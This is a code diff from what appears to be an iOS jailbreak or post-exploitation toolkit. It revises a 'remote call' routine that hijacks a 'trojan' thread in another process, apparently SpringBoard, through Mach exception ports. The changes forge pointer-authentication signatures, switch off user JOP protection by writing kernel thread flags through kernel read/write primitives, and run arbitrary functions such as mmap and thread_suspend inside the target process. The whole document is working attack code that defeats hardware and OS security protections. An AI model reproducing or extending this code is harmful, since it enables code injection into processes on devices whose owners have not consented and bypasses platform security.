@@ -805,6 +805,9 @@ static bool g_RC_preferBorrowedCallThread = false;
 static uint64_t g_RC_borrowedCandOrigFlagsThread = 0;
 static uint32_t g_RC_borrowedCandOrigFlags = 0;
 static bool g_RC_borrowedCandOrigFlagsValid = false;
+static uint64_t g_RC_trojanOrigFlagsThread = 0;
+static uint32_t g_RC_trojanOrigFlags = 0;
+static bool g_RC_trojanOrigFlagsValid = false;
 
 static void rc_current_os_version(char *outBuf, size_t cap)
 {
@@ -1931,6 +1934,20 @@ static bool rc_signed_state_valid(uint64_t signerThread,
     return true;
 }
 
+static kern_return_t rc_reply_original_state_kr(uint64_t threadAddr,
+                                                ExceptionMessage *exc,
+                                                const arm_thread_state64_internal *origState)
+{
+    arm_thread_state64_internal replyState = origState ? *origState : exc->threadState;
+    replyState.__flags = exc->threadState.__flags;
+    bool stripOriginal = rc_thread_has_disabled_user_jop(threadAddr);
+    uint64_t restorePC = stripOriginal ? native_strip(replyState.__pc) : replyState.__pc;
+    uint64_t restoreLR = stripOriginal ? native_strip(replyState.__lr) : replyState.__lr;
+    sign_state(threadAddr, &replyState, restorePC, restoreLR);
+    rc_prepare_exception_reply(threadAddr);
+    return reply_with_state_kr(exc, &replyState);
+}
+
 bool remote_call_current_success(void)
 {
     return g_RC_success;
@@ -2079,7 +2096,7 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
         for (NSNumber *t in g_RC_threadList) {
             clear_guard_exception(t.unsignedLongLongValue);
         }
-        (void)reply_with_state_kr(&exc, &exc.threadState);
+        (void)rc_reply_original_state_kr(g_RC_trojanThreadAddr, &exc, &exc.threadState);
         g_RC_creatorParkAbortedUnchanged = true;
         g_RC_success = false;
         return 0;
@@ -2105,8 +2122,7 @@ uint64_t do_remote_call_temp_internal(int timeout, const char *name,
                 name ?: "?",
                 (unsigned long long)exc.threadState.__pc,
                 (unsigned long long)exc.threadState.__lr);
-        rc_prepare_exception_reply(g_RC_trojanThreadAddr);
-        (void)reply_with_state_kr(&exc, &g_RC_originalState);
+        (void)rc_reply_original_state_kr(g_RC_trojanThreadAddr, &exc, &g_RC_originalState);
         g_RC_creatorParkAbortedUnchanged = true;
         g_RC_crossingPoisoned = true;
         g_RC_success = false;
@@ -2261,7 +2277,10 @@ static bool rc_resync_trojan_after_wait2_timeout(const char *name)
     park.__sp    = g_RC_originalState.__sp;
     park.__fp    = g_RC_originalState.__fp;
     park.__flags = late.threadState.__flags;
-    sign_state(g_RC_trojanThreadAddr, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
+    uint64_t parkSigner = rc_thread_has_disabled_user_jop(g_RC_callThreadAddr)
+        ? g_RC_callThreadAddr
+        : g_RC_trojanThreadAddr;
+    sign_state(parkSigner, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
     rc_prepare_exception_reply(g_RC_callThreadAddr);
     reply_with_state(&late, &park);
     RC_DIAG("resync/%s reparked at 0x301 after wait2 timeout", name ?: "?");
@@ -2402,7 +2421,10 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
     // even though the exception arrives on the synthetic call thread.
     // Signing with callThreadAddr produced uncatchable RET→0x401 SIGBUS.
     const uint64_t tW1Done = rc_now_us();
-    sign_state(g_RC_trojanThreadAddr, &exc.threadState, pcAddr, FAKE_LR_TROJAN);
+    uint64_t signer = rc_thread_has_disabled_user_jop(g_RC_callThreadAddr)
+        ? g_RC_callThreadAddr
+        : g_RC_trojanThreadAddr;
+    sign_state(signer, &exc.threadState, pcAddr, FAKE_LR_TROJAN);
     if (gIsPACSupported &&
         (!exc.threadState.__pc || exc.threadState.__pc == (uint64_t)-1 ||
          !exc.threadState.__lr || exc.threadState.__lr == (uint64_t)-1)) {
@@ -2568,6 +2590,33 @@ uint64_t do_remote_call_stable_addr_internal(int timeout, uint64_t pcAddr, const
 
 static bool restore_trojan_thread_timeout(arm_thread_state64_internal *state, int maxWaitMS)
 {
+    bool canRestoreFlags = (g_RC_trojanOrigFlagsValid &&
+                            g_RC_trojanOrigFlagsThread == g_RC_trojanThreadAddr &&
+                            off_thread_machine_flags != 0 &&
+                            is_kaddr_valid(g_RC_trojanThreadAddr));
+    bool canSuspendViaCallThread = (canRestoreFlags &&
+                                    g_RC_creatingExtraThread &&
+                                    is_kaddr_valid(g_RC_callThreadAddr) &&
+                                    !g_RC_crossingPoisoned &&
+                                    MACH_PORT_VALID(g_RC_secondExceptionPort) &&
+                                    g_RC_pid != 0 &&
+                                    rc_local_sym("thread_suspend") != 0 &&
+                                    rc_local_sym("thread_resume") != 0);
+    mach_port_t trojanPort = MACH_PORT_NULL;
+    bool deallocTrojanPort = false;
+    if (canSuspendViaCallThread) {
+        trojanPort = (mach_port_t)task_find_port_for_thread(g_RC_taskAddr, g_RC_trojanThreadAddr);
+        if (trojanPort == MACH_PORT_NULL && rc_local_sym("mach_thread_self") != 0) {
+            uint64_t selfPort = do_remote_call_temp(100, "mach_thread_self", 0, 0, 0, 0, 0, 0, 0, 0);
+            if (g_RC_success && selfPort != 0 && selfPort != (uint64_t)-1) {
+                trojanPort = (mach_port_t)selfPort;
+                deallocTrojanPort = true;
+            } else {
+                g_RC_success = true;
+            }
+        }
+    }
+
     ExceptionMessage exc;
     int restoreTimeoutMS = maxWaitMS > 0 ? maxWaitMS : (g_RC_stableExceptionTimeoutFloorMS > 0 ? g_RC_stableExceptionTimeoutFloorMS : 20000);
     if (restoreTimeoutMS < 500) restoreTimeoutMS = 500;
@@ -2578,6 +2627,15 @@ static bool restore_trojan_thread_timeout(arm_thread_state64_internal *state, in
         printf("[%s:%d] Failed to receive exception while restoring within %dms\n",
                __FUNCTION__, __LINE__, restoreTimeoutMS);
         return false;
+    }
+
+    bool suspended = false;
+    if (canSuspendViaCallThread && trojanPort != MACH_PORT_NULL) {
+        uint64_t suspRet = do_remote_call_stable(200, "thread_suspend", (uint64_t)trojanPort, 0, 0, 0, 0, 0, 0, 0);
+        suspended = (g_RC_success && suspRet == 0);
+        if (!suspended) {
+            g_RC_success = true;
+        }
     }
 
     RC_DIAG("restore_trojan_thread caught excPC=0x%llx excLR=0x%llx — restoring original PC=0x%llx LR=0x%llx",
@@ -2592,6 +2650,30 @@ static bool restore_trojan_thread_timeout(arm_thread_state64_internal *state, in
     sign_state(g_RC_trojanThreadAddr, state, restorePC, restoreLR);
     rc_prepare_exception_reply(g_RC_trojanThreadAddr);
     reply_with_state(&exc, state);
+
+    if (suspended) {
+        kwrite32(g_RC_trojanThreadAddr + off_thread_machine_flags, g_RC_trojanOrigFlags);
+        g_RC_trojanOrigFlagsValid = false;
+        g_RC_trojanOrigFlagsThread = 0;
+        (void)do_remote_call_stable(200, "thread_resume", (uint64_t)trojanPort, 0, 0, 0, 0, 0, 0, 0);
+        if (deallocTrojanPort &&
+            rc_local_sym("task_self_trap") != 0 &&
+            rc_local_sym("mach_port_deallocate") != 0) {
+            uint64_t targetTaskPort = do_remote_call_stable(200, "task_self_trap", 0, 0, 0, 0, 0, 0, 0, 0);
+            if (g_RC_success && targetTaskPort != 0 && targetTaskPort != (uint64_t)-1) {
+                (void)do_remote_call_stable(200, "mach_port_deallocate", targetTaskPort, (uint64_t)trojanPort, 0, 0, 0, 0, 0, 0);
+            } else {
+                g_RC_success = true;
+            }
+        }
+        RC_DIAG("restore_trojan_thread restored origFlags=0x%x via suspend/resume port=0x%x",
+                g_RC_trojanOrigFlags, (unsigned)trojanPort);
+    } else if (canRestoreFlags) {
+        kwrite32(g_RC_trojanThreadAddr + off_thread_machine_flags, g_RC_trojanOrigFlags);
+        g_RC_trojanOrigFlagsValid = false;
+        g_RC_trojanOrigFlagsThread = 0;
+        RC_DIAG("restore_trojan_thread restored origFlags=0x%x directly", g_RC_trojanOrigFlags);
+    }
     RC_DIAG("restore_trojan_thread reply sent — original thread resumed");
     return true;
 }
@@ -2670,12 +2752,22 @@ static bool rc_release_parked_call_thread(int waitTimeoutMS, int pollAttempts)
         }
         arm_thread_state64_internal restore = g_RC_callOriginalState;
         restore.__flags = exc.threadState.__flags;
-        bool stripCall = rc_thread_has_disabled_user_jop(g_RC_trojanThreadAddr);
+        uint64_t restoreSigner = rc_thread_has_disabled_user_jop(g_RC_callThreadAddr)
+            ? g_RC_callThreadAddr
+            : g_RC_trojanThreadAddr;
+        bool stripCall = rc_thread_has_disabled_user_jop(restoreSigner);
         uint64_t restorePC = stripCall ? native_strip(restore.__pc) : restore.__pc;
         uint64_t restoreLR = stripCall ? native_strip(restore.__lr) : restore.__lr;
-        sign_state(g_RC_trojanThreadAddr, &restore, restorePC, restoreLR);
+        sign_state(restoreSigner, &restore, restorePC, restoreLR);
         rc_prepare_exception_reply(g_RC_callThreadAddr);
         reply_with_state(&exc, &restore);
+        if (g_RC_borrowedCandOrigFlagsValid &&
+            g_RC_borrowedCandOrigFlagsThread == g_RC_callThreadAddr &&
+            off_thread_machine_flags != 0) {
+            kwrite32(g_RC_callThreadAddr + off_thread_machine_flags, g_RC_borrowedCandOrigFlags);
+            g_RC_borrowedCandOrigFlagsValid = false;
+            g_RC_borrowedCandOrigFlagsThread = 0;
+        }
         g_RC_borrowedCallThread = false;
         memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
         RC_DIAG("restored borrowed call thread 0x%llx to original state",
@@ -2748,6 +2840,10 @@ void abandon_remote_call_internal(void) {
     g_RC_success = false;
     g_RC_creatingExtraThread = false;
     g_RC_borrowedCallThread = false;
+    g_RC_borrowedCandOrigFlagsValid = false;
+    g_RC_borrowedCandOrigFlagsThread = 0;
+    g_RC_trojanOrigFlagsValid = false;
+    g_RC_trojanOrigFlagsThread = 0;
     memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
     g_RC_vphoneBridge = false;
     g_RC_trojanMem = 0;
@@ -2838,7 +2934,10 @@ static bool rc_try_kill_parked_synthetic_thread(int waitTimeoutMS, int pollAttem
     }
 
     exc.threadState.__x[0] = 0;
-    sign_state(g_RC_trojanThreadAddr, &exc.threadState, exitAddr, FAKE_LR_TROJAN);
+    uint64_t exitSigner = rc_thread_has_disabled_user_jop(g_RC_callThreadAddr)
+        ? g_RC_callThreadAddr
+        : g_RC_trojanThreadAddr;
+    sign_state(exitSigner, &exc.threadState, exitAddr, FAKE_LR_TROJAN);
     if (!terminus_is_active() && gIsPACSupported &&
         (!exc.threadState.__pc || exc.threadState.__pc == (uint64_t)-1 ||
          !exc.threadState.__lr || exc.threadState.__lr == (uint64_t)-1)) {
@@ -2945,6 +3044,10 @@ int destroy_remote_call_internal(void) {
     g_RC_success = false;
     g_RC_creatingExtraThread = false;
     g_RC_borrowedCallThread = false;
+    g_RC_borrowedCandOrigFlagsValid = false;
+    g_RC_borrowedCandOrigFlagsThread = 0;
+    g_RC_trojanOrigFlagsValid = false;
+    g_RC_trojanOrigFlagsThread = 0;
     memset(&g_RC_callOriginalState, 0, sizeof(g_RC_callOriginalState));
     // The original thread is back, so nothing of ours is left in SpringBoard to
     // poison or to protect. This is also the teardown that releases any ports a
@@ -3437,6 +3540,10 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     // next to a SpringBoard that cannot be brought back without a respawn.
     g_RC_crossingPoisoned = false;
     g_RC_creatorParkAbortedUnchanged = false;
+    g_RC_trojanOrigFlagsValid = false;
+    g_RC_trojanOrigFlagsThread = 0;
+    g_RC_borrowedCandOrigFlagsValid = false;
+    g_RC_borrowedCandOrigFlagsThread = 0;
     g_RC_bridgeDiag[0] = '\0';
     g_RC_failDiag[0] = '\0';
 
@@ -3700,7 +3807,8 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         }
 
         if (task == g_RC_taskAddr) {
-            if (!rc_disable_user_jop(currThread)) {
+            bool jopOk = terminus_is_active() ? rc_disable_user_jop(currThread) : true;
+            if (!jopOk) {
                 RC_DIAG("disable_user_jop failed on thread=0x%llx, skipping", (unsigned long long)currThread);
             } else if (!set_exception_port_on_thread(g_RC_firstExceptionPort, currThread, useMigFilterBypass)) {
                 printf("[%s:%d] Set exception port on thread:0x%llx failed\n", __FUNCTION__, __LINE__, (unsigned long long)currThread);
@@ -3853,12 +3961,49 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         for (NSNumber *t in g_RC_threadList) {
             rc_prepare_exception_reply(t.unsignedLongLongValue);
         }
-        reply_with_state(&exc2, &exc2.threadState);
+        if (rc_thread_has_disabled_user_jop(g_RC_trojanThreadAddr)) {
+            (void)rc_reply_original_state_kr(g_RC_trojanThreadAddr, &exc2, &exc2.threadState);
+        } else {
+            reply_with_state(&exc2, &exc2.threadState);
+        }
     }
     RC_DIAG("pre-creator drain done hits=%d", drainHits);
 
+    if (!g_RC_trojanThreadAddr && off_thread_options != 0) {
+        uint64_t remainingAddr = 0;
+        unsigned remainingMatches = 0;
+        for (NSNumber *t in g_RC_threadList) {
+            uint64_t addr = t.unsignedLongLongValue;
+            if (thread_get_options(addr) & TH_IN_MACH_EXCEPTION_BIT) {
+                remainingAddr = addr;
+                remainingMatches++;
+            }
+        }
+        if (remainingMatches == 1 && is_kaddr_valid(remainingAddr)) {
+            g_RC_trojanThreadAddr = remainingAddr;
+        }
+    }
     if (!g_RC_trojanThreadAddr)
         g_RC_trojanThreadAddr = firstThread;
+
+    if (!terminus_is_active() && off_thread_machine_flags != 0 && !pac_remote_oracle_ready()) {
+        g_RC_trojanOrigFlags = kread32(g_RC_trojanThreadAddr + off_thread_machine_flags);
+        g_RC_trojanOrigFlagsThread = g_RC_trojanThreadAddr;
+        g_RC_trojanOrigFlagsValid = true;
+        if (!rc_disable_user_jop(g_RC_trojanThreadAddr)) {
+            g_RC_trojanOrigFlagsValid = false;
+            g_RC_trojanOrigFlagsThread = 0;
+            RC_FAIL_DIAG("disable_user_jop trapped failed");
+            RC_DIAG("disable_user_jop failed on trapped thread=0x%llx — restoring unchanged",
+                    (unsigned long long)g_RC_trojanThreadAddr);
+            rc_prepare_exception_reply(g_RC_trojanThreadAddr);
+            (void)reply_with_state_kr(&exc, &exc.threadState);
+            g_RC_creatorParkAbortedUnchanged = true;
+            remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
+            abandon_remote_call();
+            return -1;
+        }
+    }
 
     uint64_t trojanUpcb = (is_kaddr_valid(g_RC_trojanThreadAddr) && off_thread_machine_upcb != 0)
         ? kread_ptr(g_RC_trojanThreadAddr + off_thread_machine_upcb) : 0;
@@ -3875,8 +4020,13 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                      (unsigned long long)newState.__pc,
                      (unsigned long long)newState.__lr);
         RC_DIAG("creator-park remote_pac failed — restoring unchanged");
-        rc_prepare_exception_reply(g_RC_trojanThreadAddr);
-        (void)reply_with_state_kr(&exc, &exc.threadState);
+        (void)rc_reply_original_state_kr(g_RC_trojanThreadAddr, &exc, &exc.threadState);
+        if (g_RC_trojanOrigFlagsValid && g_RC_trojanOrigFlagsThread == g_RC_trojanThreadAddr &&
+            off_thread_machine_flags != 0) {
+            kwrite32(g_RC_trojanThreadAddr + off_thread_machine_flags, g_RC_trojanOrigFlags);
+            g_RC_trojanOrigFlagsValid = false;
+            g_RC_trojanOrigFlagsThread = 0;
+        }
         g_RC_creatorParkAbortedUnchanged = true;
         remote_call_note_init_failure(RemoteCallInitFailureOther, targetPid);
         abandon_remote_call();
@@ -4304,7 +4454,10 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             g_RC_callThreadAddr = cand;
 
             arm_thread_state64_internal park = callExc.threadState;
-            sign_state(g_RC_trojanThreadAddr, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
+            uint64_t parkSigner = rc_thread_has_disabled_user_jop(cand)
+                ? cand
+                : g_RC_trojanThreadAddr;
+            sign_state(parkSigner, &park, FAKE_PC_TROJAN, FAKE_LR_TROJAN);
             rc_prepare_exception_reply(cand);
             reply_with_state(&callExc, &park);
 
@@ -4331,6 +4484,26 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
     }
     (void)parkedViaGuard;
 
+    RC_DIAG("Calling first stable getpid before restoring creator...");
+    g_RC_pid = (int)do_remote_call_stable(100, "getpid", 0, 0, 0, 0, 0, 0, 0, 0);
+    RC_DIAG("first stable getpid result pid=%d", g_RC_pid);
+
+    // The stable call is the first proof that the synthetic thread is really
+    // parked at 0x301 and answers on secondExceptionPort. If it did not,
+    // fail while the creator thread can still be restored cleanly.
+    if (!g_RC_success || !g_RC_pid) {
+        if (!g_RC_borrowedCallThread) {
+            g_RC_preferBorrowedCallThread = true;
+        }
+        RC_FAIL_DIAG("first stable getpid failed (ok=%d pid=%d call=0x%llx bor=%d)",
+                     (int)g_RC_success, g_RC_pid,
+                     (unsigned long long)g_RC_callThreadAddr, (int)g_RC_borrowedCallThread);
+        RC_DIAG("first stable getpid failed (success=%d) — restoring creator",
+                (int)g_RC_success);
+        fail_after_creator_park(RemoteCallInitFailureCallThread, targetPid);
+        return -1;
+    }
+
     RC_DIAG("Calling restore_trojan_thread...");
     if (!restore_trojan_thread(&g_RC_originalState)) {
         RC_FAIL_DIAG("restore original after pthread failed");
@@ -4340,29 +4513,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         fail_after_creator_park(RemoteCallInitFailureRestoreOriginal, targetPid);
         return -1;
     }
-    RC_DIAG("Original thread restored, calling first stable getpid...");
-
-    g_RC_pid = (int)do_remote_call_stable(100, "getpid", 0, 0, 0, 0, 0, 0, 0, 0);
-    RC_DIAG("first stable getpid result pid=%d", g_RC_pid);
-
-    // The stable call is the first proof that the synthetic thread is really
-    // parked at 0x301 and answers on secondExceptionPort. If it did not, the
-    // session is unusable — bail instead of falling through to the unconditional
-    // `g_RC_success = true` at the end, which used to hand callers a live-looking
-    // but broken session (every later objc_msgSend then went nowhere).
-    if (!g_RC_success || !g_RC_pid) {
-        if (!g_RC_borrowedCallThread) {
-            g_RC_preferBorrowedCallThread = true;
-        }
-        RC_FAIL_DIAG("first stable getpid failed (ok=%d pid=%d call=0x%llx bor=%d)",
-                     (int)g_RC_success, g_RC_pid,
-                     (unsigned long long)g_RC_callThreadAddr, (int)g_RC_borrowedCallThread);
-        RC_DIAG("first stable getpid failed (success=%d) — tearing down session",
-                (int)g_RC_success);
-        remote_call_note_init_failure(RemoteCallInitFailureCallThread, targetPid);
-        destroy_remote_call();
-        return -1;
-    }
+    RC_DIAG("Original thread restored");
 
     g_RC_trojanMem = do_remote_call_stable(1000, "mmap", 0, PAGE_SIZE, VM_PROT_READ | VM_PROT_WRITE, MAP_PRIVATE | MAP_ANON, (uint64_t)-1, 0, 0, 0);
     RC_DIAG("stable mmap result=0x%llx", (unsigned long long)g_RC_trojanMem);
